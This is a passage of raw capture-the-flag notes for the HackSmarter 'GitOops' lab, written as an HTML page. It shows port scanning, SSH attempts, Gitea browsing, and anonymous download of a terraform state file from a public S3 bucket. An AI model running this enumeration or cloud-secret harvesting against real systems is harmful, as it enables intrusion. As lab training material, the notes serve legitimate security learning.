@@ -1,0 +1,2310 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GitOops Raw Notes — Manthan Bhatt</title>
+<meta name="description" content="Unedited engagement notes from the HackSmarter GitOops lab.">
+<link rel="icon" href="/favicon.svg">
+<script>try{var t=localStorage.getItem('theme');if(t==='dark'||(!t&&matchMedia('(prefers-color-scheme: dark)').matches))document.documentElement.classList.add('dark')}catch(e){}</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@600&family=IBM+Plex+Sans:wght@400;600&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{--paper:#F5F4F0;--paper-dim:#ECEAE3;--ink:#14151A;--ink-soft:#4A4A47;--line:#C9C7BE;--stamp:#9C2B2B;--accent-muted:#6B6455}
+:root.dark{--paper:#1A1A18;--paper-dim:#232320;--ink:#EDEBE4;--ink-soft:#A8A69C;--line:#3A3935;--stamp:#D4645F;--accent-muted:#8C8778}
+*{box-sizing:border-box}body{margin:0;background:var(--paper);color:var(--ink);font-family:'IBM Plex Sans',sans-serif;line-height:1.6}
+.wrap{max-width:920px;margin:0 auto;padding:0 24px 64px}
+.top{display:flex;justify-content:space-between;padding:20px 0;border-bottom:1px solid var(--line);font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.08em;text-transform:uppercase}
+.top a{color:var(--ink-soft);text-decoration:none}.top a:hover{color:var(--ink)}
+.banner{border-left:2px solid var(--stamp);background:var(--paper-dim);padding:14px 18px;margin:28px 0;font-size:14.5px;color:var(--ink-soft)}
+.banner b{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--stamp);display:block;margin-bottom:4px;font-weight:500}
+#out h1,#out h2{font-family:'IBM Plex Serif',serif;font-weight:600;border-top:1px solid var(--line);padding-top:22px;margin-top:36px}
+#out h3,#out h4{font-family:'IBM Plex Mono',monospace;font-size:14px;letter-spacing:.04em;margin-top:26px}
+#out p,#out li{color:var(--ink-soft);font-size:15px}
+#out code{font-family:'IBM Plex Mono',monospace;font-size:12.5px;background:var(--paper-dim);padding:1px 4px}
+#out pre{background:var(--paper-dim);border:1px solid var(--line);padding:12px 14px;overflow-x:auto;font-size:12px;line-height:1.5}
+#out pre code{background:none;padding:0}
+#out img{max-width:100%;border:1px solid var(--line);display:block;margin:14px 0}
+#out table{border-collapse:collapse;font-size:13.5px}#out td,#out th{border:1px solid var(--line);padding:6px 8px}
+</style></head><body><div class="wrap">
+<nav class="top"><a href="./">← GitOops case file</a><a href="/#writeups">Case files</a></nav>
+<div class="banner"><b>Raw notes</b>These are my unedited notes, written live during the engagement. Tokens, keys, flags and my listener IP are redacted. The case file and the Medium post were written with the help of AI from these notes.</div>
+<div id="out"></div></div>
+<script type="text/markdown" id="md"># Target
+- Box / room: [GitOops](https://www.hacksmarter.org/courses/d6c75815-8e7b-4d90-9ebf-c619176ae2d9/take)
+- IP / vhost: 10.1.238.34
+- Difficulty: Hard
+
+## Initial Setup:
+
+- Setting up IP as variable
+
+```bash
+[manthan@manthanbhatt ~]$ export target=10.1.238.34
+[manthan@manthanbhatt ~]$ echo $target
+10.1.238.34
+[manthan@manthanbhatt ~]$ 
+```
+
+# Enumeration
+## Port Scan
+
+```bash
+[manthan@manthanbhatt ~]$ rustscan -a $target -- -A -sC -sV
+.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.
+| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \ |  `| |
+| .-. \| {_} |.-._} } | |  .-._} }\     }/  /\  \| |\  |
+`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'
+The Modern Day Port Scanner.
+________________________________________
+: http://discord.skerritt.blog         :
+: https://github.com/RustScan/RustScan :
+ --------------------------------------
+You miss 100% of the ports you don't scan. - RustScan
+
+[~] The config file is expected to be at "/home/manthan/.rustscan.toml"
+[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers
+[!] Your file limit is very small, which negatively impacts RustScan's speed. Use the Docker image, or up the Ulimit with '--ulimit 5000'. 
+Open 10.1.238.34:22
+Open 10.1.238.34:80
+Open 10.1.238.34:443
+Open 10.1.238.34:2222
+[~] Starting Script(s)docs.
+[>] Running script "nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -A -sC -sV" on ip 10.1.238.34
+Depending on the complexity of the script, results may take some time to appear.
+[~] Starting Nmap 7.993 ( https://nmap.org ) at 2026-11-23 19:11 +0530
+NSE: Loaded 159 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 19:11
+Completed NSE at 19:11, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 19:11
+Completed NSE at 19:11, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 19:11
+Completed NSE at 19:11, 0.00s elapsed
+Initiating Ping Scan at 19:11
+Scanning 10.1.238.34 [2 ports]
+Completed Ping Scan at 19:11, 0.26s elapsed (1 total hosts)
+mass_dns: Using DNS server 192.168.1.1
+Initiating Parallel DNS resolution of 1 host. at 19:11
+mass_dns: 1/1 [#: 1, OK: 0, NX: 1, DR: 0, SF: 0, TR: 1, SY: 0]
+Completed Parallel DNS resolution of 1 host. at 19:11, 0.50s elapsed
+Initiating Connect Scan at 19:11
+Scanning 10.1.238.34 [4 ports]
+Discovered open port 22/tcp on 10.1.238.34
+Discovered open port 443/tcp on 10.1.238.34
+Discovered open port 80/tcp on 10.1.238.34
+Discovered open port 2222/tcp on 10.1.238.34
+Completed Connect Scan at 19:11, 0.26s elapsed (4 total ports)
+Initiating Service scan at 19:11
+Scanning 4 services on 10.1.238.34
+Completed Service scan at 19:11, 14.83s elapsed (4 services on 1 host)
+NSE: Script scanning 10.1.238.34.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 19:11
+NSE Timing: About 99.83% done; ETC: 19:11 (0:00:00 remaining)
+Completed NSE at 19:12, 38.29s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 19:12
+Completed NSE at 19:12, 2.87s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 19:12
+Completed NSE at 19:12, 0.00s elapsed
+Nmap scan report for 10.1.238.34
+Host is up, received syn-ack (0.26s latency).
+Scanned at 2026-11-23 19:11:10 IST for 56s
+
+PORT     STATE SERVICE  REASON  VERSION
+22/tcp   open  ssh      syn-ack OpenSSH 9.6p1 Ubuntu 3ubuntu13.14 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 bc:91:67:eb:6f:74:0d:77:96:58:89:79:97:b1:45:6e (ECDSA)
+| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBMcVJO47hHtzVvmtSZsRIwagzL+llBAYoV1YBkiqwmQYuO6akM0zEWPo4l9kyUb3WDb6o5C1vFJk/Oe6m24+zHU=
+|   256 b3:f4:88:23:ef:c6:86:1d:08:4c:ae:ba:60:03:2a:54 (ED25519)
+|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHCpnEp/WKF956sihYild8eq4y1sPm65UZ5RspZ0Av3I
+
+80/tcp   open  http     syn-ack nginx 1.24.0 (Ubuntu)
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+|_http-title: Did not follow redirect to https://10.1.238.34/
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+
+443/tcp  open  ssl/http syn-ack nginx 1.24.0 (Ubuntu)
+|_ssl-date: TLS randomness does not represent time
+| tls-alpn: 
+|   http/1.1
+|   http/1.0
+|_  http/0.9
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+| ssl-cert: Subject: commonName=gitoops.local
+| Subject Alternative Name: DNS:gitoops.local, DNS:*.gitoops.local
+| Issuer: commonName=gitoops.local
+| Public Key type: rsa
+| Public Key bits: 4096
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2025-10-29T20:17:03
+| Not valid after:  2035-10-27T20:17:03
+| MD5:     4472 0bc3 c017 23d6 b9b7 97f3 89b1 f6aa
+| SHA-1:   78e3 e764 9479 9146 fe9b d38b 2a44 eebd b1c3 f92f
+| SHA-256: 7aa7 600e 4b7b 3e17 6b52 d7c8 460a ab71 d5b8 5452 b465 c728 3c0c 8d73 c2eb 7e85
+| -----BEGIN CERTIFICATE-----
+| MIIFCjCCAvKgAwIBAgIUcXyBr9yHUkPvOLC3lTMyiEJgu0MwDQYJKoZIhvcNAQEL
+| BQAwGDEWMBQGA1UEAwwNZ2l0b29wcy5sb2NhbDAeFw0yNTEwMjkyMDE3MDNaFw0z
+| NTEwMjcyMDE3MDNaMBgxFjAUBgNVBAMMDWdpdG9vcHMubG9jYWwwggIiMA0GCSqG
+| SIb3DQEBAQUAA4ICDwAwggIKAoICAQCX9Jn8oZgLfg6jQrypwGDoEOi7Q6XCFeVE
+| dJCkey9El2lb/roY1MHOLrzS78dSNDOc/5BCu/C/0FOMyTu3vHnmvVYCbmN8Nx+h
+| GppIS32A8H9rWvg9AL9hFMVaVPXtKVD7tmgZf1a2purk7McHiMMwkn3MSWhYQTKC
+| GMHTR3slH2OhDP+qXkxOuIB3g6csVqQNbpgiAchlueM0/pxgbFUFyVGHd82av15U
+| 83UIdaYBMYe8UytgjygIFDLvds7k7MKDI/ej+RgrRwJSE52iW7DX4SLkxBs0/lza
+| EyGYLW25UVaETx1fYv9HhySrgRIfJ1t7JNkDokx+RVGYm7G3vNTTYR1/wNwD8V93
+| wsj1l5t8Qmlu/kYS/rde1GE0JiG5YguhwydEXje6c88j+KQ49cbG/83rh1R1TtBa
+| /RUYdyWZSYu8qsOLFh1hh99gchUBAgvt3hYmh6ase2QdRr8+0RYYc0GG8ypOurKh
+| et4SZriuXp/XLCvSuP4afDERBsN3mRYElO7mYGwrQ1T5sDWJg4jIXxiLx3bcw1Oq
+| kCXPvtIVslwV2JO70nOtYdko18J/bPTqY//gTxGtMNZQK0K96A2KUd8e/yF9OXHh
+| C+hKjeag4h46RYMAmboxTOgjlpy3ycQoN0oSM/wjSqNife8FvOr03ST9KUecshAt
+| eDx/v6NF+QIDAQABo0wwSjApBgNVHREEIjAggg1naXRvb3BzLmxvY2Fsgg8qLmdp
+| dG9vcHMubG9jYWwwHQYDVR0OBBYEFAO0il1TN35/O0AELNSg/0MTuyNaMA0GCSqG
+| SIb3DQEBCwUAA4ICAQA6Rkw3SkdMLd/12tdi7WmYgPwprRXLJzSZF2ZSlFIpbyqE
+| K+VqJghif5cYxo9IdQcTHmsgBB+bUtSqBqIZ+8ae0gZVe2yndyJkxF4zIoC29CxA
+| /z5Ygw+ohxGoPIq2EfYjOxYk13SdI8Nxs36/8BiHGAnoKlw3cI+maxF/jAV1RkVc
+| UZ3uz8wFzq68nTQeY90bqZoLAu6bXc61iKvPam42P5w5WxA5DNmc11CgZwb39xHj
+| sGxNAI2oxDe25fwCi6Onf04cTUE6yMBbty3JHxW4is9m4ROJ8sDy00XeIZWeyUlE
+| MwImxuyckt/amG8jyA9em21HgSwzIp6FWZ4TBz9uZCq473/xAVyqsFaWJLi/b9c0
+| i3wozLRDnrXxaRgLq/HEw0VDMEof+MbmDIC6QXRkY1BCDov6OZ6ue5VOjbbdutmi
+| uSpDjqKm4o1qZGLXRFRgvXoVzVGsVYKbIKBg7rVDyczHGUivE0+ZKdiZdfXt5Z7g
+| Sxrr7dUeG6HoXmdAaMNnvlRTu7XC5gQYhmFSAUUUtz7RwO1C63xdREHZ+DfXXVUl
+| KSZT4OlcxhlQwqfjBLet7UfCFufCuf1ItLDmtj1VJGqn4I9JcVjZwtT+Z8AmFV+3
+| yFgWHsdmnaQSqDXA4EOZ8mXKITzKa0tk7SocEuMIOGsdr/SHnWlmwOq8iXVuXg==
+|_-----END CERTIFICATE-----
+| http-methods: 
+|_  Supported Methods: HEAD GET
+|_http-title: Gitea
+
+2222/tcp open  ssh      syn-ack Golang x/crypto/ssh server (protocol 2.0)
+| ssh-hostkey: 
+|   4096 ee:58:7d:03:7a:85:14:c5:a5:79:e6:05:0e:24:77:cc (RSA)
+|_ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDU3VWNYW9iqkTjd2VLW5J1DhjL2H3/mNe1qzLPjYMG783qZF0FRYPkDduSxvefSi+nVP1nYR9croaP9bpndMqbuBQ3T5rSAwjYLpcQiB0F4AHVYxUGk/Hf1ZqFrmMRLA8u/z8gG8W8XE1D8es+TPVT0lDwMDiFt8+NbRW+vA87xytmquQgfaLQeopMOCaCE14/qb3TPqdhT63fhKjvXFy+RcQLGjbmmHn2M7zkWi8tgNhViHP8JJj4iatS63MfymLlvGMrHaAJZHrWzOayjWjjj0m5H3YFKR2X2Rz1+opOjiZtejWxU/EObiWF2FqRDHPt/5CAGhAPhLfoUwop3n0FsUJtPPvd+Mp7EuOuoOoSFZEsAUh6MNdcTT/fdldraGswnZeu4xXMv09i8NDJIiumNA+Su5bOOaoepmpa0I9XlOwR0b+6qmyLDF+ihFLbLi3K9h5oyWWRXtJZxC3uHt8BE/xeK3e0HfQhMV9UNsl/aKsdTex+rDbpzwKi4UwJcx+yrjneeN9vMdUdxYbXwfA3UtHSA8suSQ++8lwMYLTKxxa9oLm4L5OtT3WiitpwRv+uVciArqUmzY+0CZsT71IGL+j5fLhecMSfzZhIIPBu63Sb2RCzYvdqdZxxSFc0tJLzU9SdtSaqQ7Heupn6DegWKlnXRL1IDNLJQcHLft6Uew==
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 19:12
+Completed NSE at 19:12, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 19:12
+Completed NSE at 19:12, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 19:12
+Completed NSE at 19:12, 0.00s elapsed
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 57.17 seconds
+
+[manthan@manthanbhatt ~]$ 
+```
+
+### ssh (22 & 2222)
+
+```bash
+[manthan@manthanbhatt ~]$ ssh root@$target
+The authenticity of host '10.1.238.34 (10.1.238.34)' can't be established.
+ED25519 key fingerprint is: SHA256:fBHRJhhA5sPK6q5xEysiMSvvaiwMKu24nXByBcOk/74
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.1.238.34' (ED25519) to the list of known hosts.
+root@10.1.238.34: Permission denied (publickey).
+[manthan@manthanbhatt ~]$ ssh root@$target -p 2222
+The authenticity of host '[10.1.238.34]:2222 ([10.1.238.34]:2222)' can't be established.
+RSA key fingerprint is: SHA256:BSv7EFGWnAmpyPQUHktDcm2m1rMNMS7SvAugn2gV/20
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '[10.1.238.34]:2222' (RSA) to the list of known hosts.
+root@10.1.238.34: Permission denied (publickey).
+[manthan@manthanbhatt ~]$ 
+```
+
+- Using ssh keys for login.
+### Web (80 & 443)
+
+#### TODO:
+- [x] Add `gitoops.local` to hosts file
+- [ ] dirsearch
+- Basic search shown nothing
+```bash
+[manthan@manthanbhatt ~]$ dirsearch -w /usr/share/wordlists/dirb/common.txt  -u http://gitoops.local
+
+  _|. _ _  _  _  _ _|_    v0.5.0
+ (_||| _) (/_(_|| (_| )
+
+Extensions: php, asp, aspx, jsp, html, htm | HTTP method: GET | Threads: 25 | Wordlist size: 4613
+
+Target: http://gitoops.local/
+
+[19:21:28] Scanning: 
+
+Task Completed
+```
+
+- [ ] vhosts
+- [ ] surf the website
+- using `Gitea` for hosting
+
+![](img/01-gitea-homepage.png)
+
+
+- Found public repo
+
+![](img/02-gitea-explore-public-repo.png)
+
+![](img/03-public-repo-terraform-files.png)
+
+- 5 terraform files, 26 years old might get some hard-coded creds
+- Found public `S3` bucket - `gitoops-4ulyqvxd8nn6hlsc`
+
+![](img/04-settings-tf-s3-bucket.png)
+
+- Checking the bucket
+- Downloaded the terraform file
+- Used `--no-sign-request` to sign-in anonymously without using my account
+
+```bash
+[manthan@manthanbhatt GitOops]$ aws s3 ls s3://gitoops-4ulyqvxd8nn6hlsc/ --no-sign-request
+                           PRE gitcorp/
+[manthan@manthanbhatt GitOops]$ aws s3 ls s3://gitoops-4ulyqvxd8nn6hlsc/ --no-sign-request --recursive
+2026-09-24 19:05:37          0 gitcorp/
+2026-09-24 19:05:55      32385 gitcorp/terraform.tfstate
+[manthan@manthanbhatt GitOops]$ aws s3 cp s3://gitoops-4ulyqvxd8nn6hlsc/gitcorp/terraform.tfstate . --no-sign-request
+download: s3://gitoops-4ulyqvxd8nn6hlsc/gitcorp/terraform.tfstate to ./terraform.tfstate
+[manthan@manthanbhatt GitOops]$ 
+```
+
+- Checking the `terraform.tfstate` file
+
+```
+[manthan@manthanbhatt GitOops]$ cat terraform.tfstate 
+{
+  "version": 4,
+  "terraform_version": "1.11.4",
+  "serial": 11,
+  "lineage": "dc628c96-0fef-aa6c-a80a-04bbc06abd40",
+  "outputs": {},
+  "resources": [
+    {
+      "mode": "data",
+      "type": "aws_ami",
+      "name": "ubuntu",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 0,
+          "attributes": {
+            "architecture": "x86_64",
+            "arn": "arn:aws:ec2:us-east-1::image/ami-0655cec52acf2717b",
+            "block_device_mappings": [
+              {
+                "device_name": "/dev/sda1",
+                "ebs": {
+                  "delete_on_termination": "true",
+                  "encrypted": "false",
+                  "iops": "0",
+                  "snapshot_id": "snap-0ea0715c3204157c8",
+                  "throughput": "0",
+                  "volume_size": "8",
+                  "volume_type": "gp2"
+                },
+                "no_device": "",
+                "virtual_name": ""
+              },
+              {
+                "device_name": "/dev/sdb",
+                "ebs": {},
+                "no_device": "",
+                "virtual_name": "ephemeral0"
+              },
+              {
+                "device_name": "/dev/sdc",
+                "ebs": {},
+                "no_device": "",
+                "virtual_name": "ephemeral1"
+              }
+            ],
+            "boot_mode": "uefi-preferred",
+            "creation_date": "2025-03-27T06:52:03.000Z",
+            "deprecation_time": "2027-03-27T06:52:03.000Z",
+            "description": "Canonical, Ubuntu, 22.04, amd64 jammy image",
+            "ena_support": true,
+            "executable_users": null,
+            "filter": [
+              {
+                "name": "architecture",
+                "values": [
+                  "x86_64"
+                ]
+              },
+              {
+                "name": "name",
+                "values": [
+                  "ubuntu/images/hvm-ssd/ubuntu-jammy-22.04-amd64-server-*"
+                ]
+              },
+              {
+                "name": "root-device-type",
+                "values": [
+                  "ebs"
+                ]
+              },
+              {
+                "name": "virtualization-type",
+                "values": [
+                  "hvm"
+                ]
+              }
+            ],
+            "hypervisor": "xen",
+            "id": "ami-0655cec52acf2717b",
+            "image_id": "ami-0655cec52acf2717b",
+            "image_location": "amazon/ubuntu/images/hvm-ssd/ubuntu-jammy-22.04-amd64-server-20250327",
+            "image_owner_alias": "amazon",
+            "image_type": "machine",
+            "imds_support": "",
+            "include_deprecated": false,
+            "kernel_id": "",
+            "last_launched_time": "",
+            "most_recent": true,
+            "name": "ubuntu/images/hvm-ssd/ubuntu-jammy-22.04-amd64-server-20250327",
+            "name_regex": null,
+            "owner_id": "099720109477",
+            "owners": [
+              "amazon"
+            ],
+            "platform": "",
+            "platform_details": "Linux/UNIX",
+            "product_codes": [],
+            "public": true,
+            "ramdisk_id": "",
+            "root_device_name": "/dev/sda1",
+            "root_device_type": "ebs",
+            "root_snapshot_id": "snap-0ea0715c3204157c8",
+            "sriov_net_support": "simple",
+            "state": "available",
+            "state_reason": {
+              "code": "UNSET",
+              "message": "UNSET"
+            },
+            "tags": {},
+            "timeouts": null,
+            "tpm_support": "",
+            "uefi_data": null,
+            "usage_operation": "RunInstances",
+            "virtualization_type": "hvm"
+          },
+          "sensitive_attributes": []
+        }
+      ]
+    },
+    {
+      "mode": "data",
+      "type": "aws_route53_zone",
+      "name": "public",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 0,
+          "attributes": {
+            "arn": "arn:aws:route53:::hostedzone/Z082347525N0U4KNV001M",
+            "caller_reference": "b9bcd3bd-6358-4a02-af5f-37793b65cd73",
+            "comment": "",
+            "id": "Z082347525N0U4KNV001M",
+            "linked_service_description": null,
+            "linked_service_principal": null,
+            "name": "gitoops.local",
+            "name_servers": [
+              "ns-1616.awsdns-10.co.uk",
+              "ns-388.awsdns-48.com",
+              "ns-1099.awsdns-09.org",
+              "ns-684.awsdns-21.net"
+            ],
+            "primary_name_server": "ns-1616.awsdns-10.co.uk",
+            "private_zone": false,
+            "resource_record_set_count": 3,
+            "tags": {},
+            "vpc_id": null,
+            "zone_id": "Z082347525N0U4KNV001M"
+          },
+          "sensitive_attributes": []
+        }
+      ]
+    },
+    {
+      "mode": "data",
+      "type": "aws_subnet",
+      "name": "subnet",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 0,
+          "attributes": {
+            "arn": "arn:aws:ec2:us-east-1:0123456789:subnet/subnet-098198512d814b738",
+            "assign_ipv6_address_on_creation": false,
+            "availability_zone": "us-east-1a",
+            "availability_zone_id": "use1-az6",
+            "available_ip_address_count": 250,
+            "cidr_block": "10.1.0.0/24",
+            "customer_owned_ipv4_pool": "",
+            "default_for_az": false,
+            "enable_dns64": false,
+            "enable_lni_at_device_index": 0,
+            "enable_resource_name_dns_a_record_on_launch": false,
+            "enable_resource_name_dns_aaaa_record_on_launch": false,
+            "filter": [
+              {
+                "name": "tag:Name",
+                "values": [
+                  "vmGoat"
+                ]
+              }
+            ],
+            "id": "subnet-098198512d814b738",
+            "ipv6_cidr_block": "",
+            "ipv6_cidr_block_association_id": "",
+            "ipv6_native": false,
+            "map_customer_owned_ip_on_launch": false,
+            "map_public_ip_on_launch": false,
+            "outpost_arn": "",
+            "owner_id": "0123456789",
+            "private_dns_hostname_type_on_launch": "ip-name",
+            "state": "available",
+            "tags": {
+              "Name": "vmGoat"
+            },
+            "timeouts": null,
+            "vpc_id": "vpc-04836164a33a3b273"
+          },
+          "sensitive_attributes": []
+        }
+      ]
+    },
+    {
+      "mode": "data",
+      "type": "aws_vpc",
+      "name": "vpc",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 0,
+          "attributes": {
+            "arn": "arn:aws:ec2:us-east-1:0123456789:vpc/vpc-04836164a33a3b273",
+            "cidr_block": "10.1.0.0/16",
+            "cidr_block_associations": [
+              {
+                "association_id": "vpc-cidr-assoc-04b2eebf76928e05b",
+                "cidr_block": "10.1.0.0/16",
+                "state": "associated"
+              }
+            ],
+            "default": false,
+            "dhcp_options_id": "dopt-8f3c7ff5",
+            "enable_dns_hostnames": false,
+            "enable_dns_support": true,
+            "enable_network_address_usage_metrics": false,
+            "filter": [
+              {
+                "name": "tag:Name",
+                "values": [
+                  "vmGoat"
+                ]
+              }
+            ],
+            "id": "vpc-04836164a33a3b273",
+            "instance_tenancy": "default",
+            "ipv6_association_id": "",
+            "ipv6_cidr_block": "",
+            "main_route_table_id": "rtb-0c15b3900656a4ad0",
+            "owner_id": "0123456789",
+            "state": null,
+            "tags": {
+              "Name": "vmGoat"
+            },
+            "timeouts": null
+          },
+          "sensitive_attributes": []
+        }
+      ]
+    },
+    {
+      "mode": "managed",
+      "type": "aws_instance",
+      "name": "gitoops",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 1,
+          "attributes": {
+            "ami": "ami-0655cec52acf2717b",
+            "arn": "arn:aws:ec2:us-east-1:0123456789:instance/i-0fdb819ee7502c154",
+            "associate_public_ip_address": true,
+            "availability_zone": "us-east-1a",
+            "capacity_reservation_specification": [
+              {
+                "capacity_reservation_preference": "open",
+                "capacity_reservation_target": []
+              }
+            ],
+            "cpu_core_count": 1,
+            "cpu_options": [
+              {
+                "amd_sev_snp": "",
+                "core_count": 1,
+                "threads_per_core": 2
+              }
+            ],
+            "cpu_threads_per_core": 2,
+            "credit_specification": [
+              {
+                "cpu_credits": "unlimited"
+              }
+            ],
+            "disable_api_stop": false,
+            "disable_api_termination": false,
+            "ebs_block_device": [],
+            "ebs_optimized": false,
+            "enable_primary_ipv6": null,
+            "enclave_options": [
+              {
+                "enabled": false
+              }
+            ],
+            "ephemeral_block_device": [],
+            "get_password_data": false,
+            "hibernation": false,
+            "host_id": "",
+            "host_resource_group_arn": null,
+            "iam_instance_profile": "",
+            "id": "i-0fdb819ee7502c154",
+            "instance_initiated_shutdown_behavior": "stop",
+            "instance_lifecycle": "",
+            "instance_market_options": [],
+            "instance_state": "running",
+            "instance_type": "t3.medium",
+            "ipv6_address_count": 0,
+            "ipv6_addresses": [],
+            "key_name": "gitoops",
+            "launch_template": [],
+            "maintenance_options": [
+              {
+                "auto_recovery": "default"
+              }
+            ],
+            "metadata_options": [
+              {
+                "http_endpoint": "enabled",
+                "http_protocol_ipv6": "disabled",
+                "http_put_response_hop_limit": 1,
+                "http_tokens": "optional",
+                "instance_metadata_tags": "disabled"
+              }
+            ],
+            "monitoring": false,
+            "network_interface": [],
+            "outpost_arn": "",
+            "password_data": "",
+            "placement_group": "",
+            "placement_partition_number": 0,
+            "primary_network_interface_id": "eni-0115821d0db6e99c9",
+            "private_dns": "ip-10-1-0-123.ec2.internal",
+            "private_dns_name_options": [
+              {
+                "enable_resource_name_dns_a_record": false,
+                "enable_resource_name_dns_aaaa_record": false,
+                "hostname_type": "ip-name"
+              }
+            ],
+            "private_ip": "10.1.0.123",
+            "public_dns": "",
+            "public_ip": "1.1.1.1",
+            "root_block_device": [
+              {
+                "delete_on_termination": true,
+                "device_name": "/dev/sda1",
+                "encrypted": false,
+                "iops": 100,
+                "kms_key_id": "",
+                "tags": {
+                  "project": "gitoops",
+                  "terraform": "true"
+                },
+                "tags_all": {
+                  "project": "gitoops",
+                  "terraform": "true"
+                },
+                "throughput": 0,
+                "volume_id": "vol-036e38f8471d1ea07",
+                "volume_size": 8,
+                "volume_type": "gp2"
+              }
+            ],
+            "secondary_private_ips": [],
+            "security_groups": [],
+            "source_dest_check": true,
+            "spot_instance_request_id": "",
+            "subnet_id": "subnet-098198512d814b738",
+            "tags": {
+              "Name": "gitoops"
+            },
+            "tags_all": {
+              "Name": "gitoops",
+              "project": "gitoops",
+              "terraform": "true"
+            },
+            "tenancy": "default",
+            "timeouts": null,
+            "user_data": null,
+            "user_data_base64": null,
+            "user_data_replace_on_change": false,
+            "volume_tags": null,
+            "vpc_security_group_ids": [
+              "sg-0b9913296bc457ed0"
+            ]
+          },
+          "sensitive_attributes": [],
+          "private": "eyJlMmJmYjczMC1lY2FhLTExZTYtOGY4OC0zNDM2M2JjN2M0YzAiOnsiY3JlYXRlIjo2MDAwMDAwMDAwMDAsImRlbGV0ZSI6MTIwMDAwMDAwMDAwMCwicmVhZCI6OTAwMDAwMDAwMDAwLCJ1cGRhdGUiOjYwMDAwMDAwMDAwMH0sInNjaGVtYV92ZXJzaW9uIjoiMSJ9",
+          "dependencies": [
+            "aws_key_pair.ssh_key",
+            "aws_security_group.gitoops",
+            "data.aws_ami.ubuntu",
+            "data.aws_subnet.subnet",
+            "data.aws_vpc.vpc",
+            "tls_private_key.access_key"
+          ]
+        }
+      ]
+    },
+    {
+      "mode": "managed",
+      "type": "aws_key_pair",
+      "name": "ssh_key",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 1,
+          "attributes": {
+            "arn": "arn:aws:ec2:us-east-1:0123456789:key-pair/gitoops",
+            "fingerprint": "e9:17:f4:4d:be:7d:36:5a:c1:c0:31:ab:b4:ff:6a:7e",
+            "id": "gitoops",
+            "key_name": "gitoops",
+            "key_name_prefix": "",
+            "key_pair_id": "key-0d78995f7c6bb6c6f",
+            "key_type": "rsa",
+            "public_key": "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDDNgvwl0UuWWE/CmNgGoMxYHQnFF+L5D4A6akgGESEXnvwP2wtsdIejoKoLw29l0PcqG9hXY/rH14JgL/m4cpMXn72c3z32vkaAfL+55sNkzG/ytN7rzxD+z31t6cLDulEuhFU8xhfLjwxeuigHMMp/Ex2Kk1nHhrG2oGJr6BXKn0n1TASZOkYwB9imUkEUuT7yRiE4UZA7evX+1RGhrLGz+m4Z3lvV1eeKEahhePnR00tRz+eLMLWlSO2xxlzKHOuMxiwi+WpZWipffEd5X6ZNtYB1f0OVhwHLSp6j9z5/CFvOYCypsYcckVhbykpH/cVtEK3SEhiMzZ4wRNPHDm4Dv4L7uz7WL91hHPWsXJzUzaspVKFR+EgSQ7A4K6AdUH3RtBfLq3EbagdKEfB2NHeAgpGgm1iYcLnNb1j9Q5H/QotWAQd6iRwNzEOL6aDMdv8gBSNrz8T9ma54816WWyLoVroSBFmRTROCkEuec7kPV4e5IgEOqTSZhPGbRzVMjIN9UtZF+G+8bObxmhTsvYnuNzp6Pst3COtRYKZ/ARc0MS1yI9Er1/dkawGmDRVY3v5KmCyhpkgkXs2WWqGbSai+SxDfPAFe5yRxQPpcNNy6BgiN+7NnqgzAq3tfWC1QJ/B2gowuxCmrSNI173IWRKDbQnaQJaOdTLW7cXDXUSndw==",
+            "tags": {},
+            "tags_all": {
+              "project": "gitoops",
+              "terraform": "true"
+            }
